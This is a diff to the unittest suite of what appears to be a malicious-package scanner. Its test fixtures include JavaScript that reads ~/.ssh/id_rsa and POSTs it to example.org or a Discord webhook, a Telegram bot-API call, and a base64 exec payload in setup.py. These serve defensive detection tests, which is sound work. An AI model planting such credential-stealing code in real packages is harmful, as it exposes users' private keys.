@@ -51,6 +51,13 @@ const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');
 https.request('https://discord.com/api/webhooks/0/test', {method: 'POST'}).end(key);
 """
 BENIGN_JS = "module.exports = function pad(s, n) { return String(s).padStart(n); };\n"
+# Reads a credential file and posts to an ordinary host: decisive only in install-time code.
+CRED_JS = """
+const fs = require('fs'), os = require('os'), https = require('https');
+const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');
+https.request('https://example.org/upload', {method: 'POST'}).end(key);
+"""
+TELEGRAM_JS = "fetch(`https://api.telegram.org/bot${token}/sendMessage`, {method: 'POST'});\n"
 
 
 def npm_pkg(scripts: dict | None, files: dict[str, str]) -> bytes:
@@ -120,13 +127,27 @@ class Rules(unittest.TestCase):
         cred = next(r for r in reasons if r["signal"] == "credential_access")
         self.assertEqual((cred["file"], cred["line"]), ("scripts/setup.js", 3))
 
-    def test_same_code_outside_install_time_is_not_blocked(self):
-        # An SSH or webhook library legitimately mentions these; without install-time execution
-        # the score stays below block.
-        f = findings_for("npm", npm_pkg(None, {"lib.js": STEALER_JS}), "x.tgz")
-        level, s, _ = score(f)
-        self.assertNotEqual(level, "block")
-        self.assertLess(s, 70)
+    def test_credential_reads_outside_install_time_are_not_blocked(self):
+        # SSH and cloud clients legitimately read these paths; outside install time they weigh nothing.
+        f = findings_for("npm", npm_pkg(None, {"lib.js": CRED_JS}), "x.tgz")
+        self.assertEqual(score(f)[:2], ("safe", 0.0))
+
+    def test_exfil_host_blocks_anywhere_except_telegram_and_tests(self):
+        # static-v2: an exfiltration host in code that runs on import is decisive ...
+        self.assertEqual(score(findings_for("npm", npm_pkg(None, {"lib.js": STEALER_JS}), "x.tgz"))[0], "block")
+        # ... but Telegram's bot API is an ordinary messaging API for libraries ...
+        self.assertNotEqual(score(findings_for("npm", npm_pkg(None, {"bot.js": TELEGRAM_JS}), "x.tgz"))[0], "block")
+        # ... and a scanner's own tests contain attack strings on purpose.
+        for path in ("tests/fixtures.js", "src/__tests__/x.js", "lib/scan.test.js"):
+            self.assertNotEqual(score(findings_for("npm", npm_pkg(None, {path: STEALER_JS}), "x.tgz"))[0], "block", path)
+
+    def test_telegram_in_install_time_code_still_blocks(self):
+        data = npm_pkg({"postinstall": "node p.js"}, {"p.js": TELEGRAM_JS})
+        self.assertEqual(score(findings_for("npm", data, "x.tgz"))[0], "block")
+
+    def test_install_hook_alone_is_caution(self):
+        data = npm_pkg({"postinstall": "node p.js"}, {"p.js": BENIGN_JS})
+        self.assertEqual(score(findings_for("npm", data, "x.tgz"))[:2], ("caution", 30.0))
 
     def test_setup_py_counts_only_without_a_wheel(self):
         setup = f"import base64\nexec(base64.b64decode('{BLOB}'))\nfrom setuptools import setup\nsetup()\n"
@@ -135,8 +156,10 @@ class Rules(unittest.TestCase):
         self.assertEqual(score(no_wheel)[0], "block")
         self.assertIn(("encoded_blob", True), {(x.signal, x.install_time) for x in no_wheel})
         with_wheel = findings_for("pypi", sdist, "zz-1.0.tar.gz", has_wheel=True)
-        self.assertNotEqual(score(with_wheel)[0], "block")
-        self.assertIn("obfuscated_exec", {x.signal for x in with_wheel})
+        self.assertNotIn("install_hook", {x.signal for x in with_wheel})
+        self.assertIn(("obfuscated_exec", False), {(x.signal, x.install_time) for x in with_wheel})
+        # static-v2: executing decoded data is decisive wherever it appears.
+        self.assertEqual(score(with_wheel)[0], "block")
 
     def test_pth_import_is_install_time(self):
         f = findings_for("pypi", wheel({"zz_hook.pth": "import os; os.system('true')\n", "zz/__init__.py": ""}), "x.whl")
@@ -258,7 +281,7 @@ class Offline(unittest.TestCase):
         self.assertEqual(rep.level, "block")
 
     def test_registry_facts_override_what_the_archive_suggests(self):
-        pkg = npm_pkg(None, {"s.js": STEALER_JS})
+        pkg = npm_pkg(None, {"s.js": CRED_JS})
         plain = analyse_archives("npm", "zz", "1.0.0", [("x.tgz", pkg)])
         told = analyse_archives("npm", "zz", "1.0.0", [("x.tgz", pkg)], install_scripts={"postinstall": "node s.js", "test": "x"})
         self.assertNotEqual(plain.level, "block")
